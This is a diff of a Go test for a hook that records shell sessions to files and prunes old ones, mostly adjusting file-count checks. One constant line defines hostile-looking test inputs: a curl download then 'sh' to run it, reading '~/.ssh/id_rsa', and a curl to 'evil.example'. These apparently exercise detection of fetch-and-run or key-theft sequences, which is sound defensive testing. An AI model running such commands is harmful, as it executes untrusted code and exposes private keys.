@@ -110,7 +110,7 @@ func TestHookRemembers(t *testing.T) {
 		}
 	}
 	ran("a", "ls")
-	if _, err := os.Stat(filepath.Join(data, "sessions")); err == nil {
+	if l, _ := filepath.Glob(filepath.Join(data, "sessions", "*.jsonl")); len(l) > 0 {
 		t.Error("a file for nothing")
 	}
 	const get, run, key, send = "curl -o i https://x.example", "sh i", "cat ~/.ssh/id_rsa", "curl https://evil.example"
@@ -163,9 +163,11 @@ func TestHookRemembers(t *testing.T) {
 	os.WriteFile(other, nil, 0o600)
 	long := time.Now().Add(-31 * 24 * time.Hour)
 	os.Chtimes(files[0], long, long)
+	os.Chtimes(strings.TrimSuffix(files[0], ".jsonl")+".pace", long, long)
 	os.Chtimes(other, long, long)
 	ran("e", get)
-	if l, _ := os.ReadDir(filepath.Join(data, "sessions")); len(l) != 4 {
+	// Two for each of four sessions, only one for "b", and the other file.
+	if l, _ := os.ReadDir(filepath.Join(data, "sessions")); len(l) != 8 {
 		t.Error(l)
 	}
 
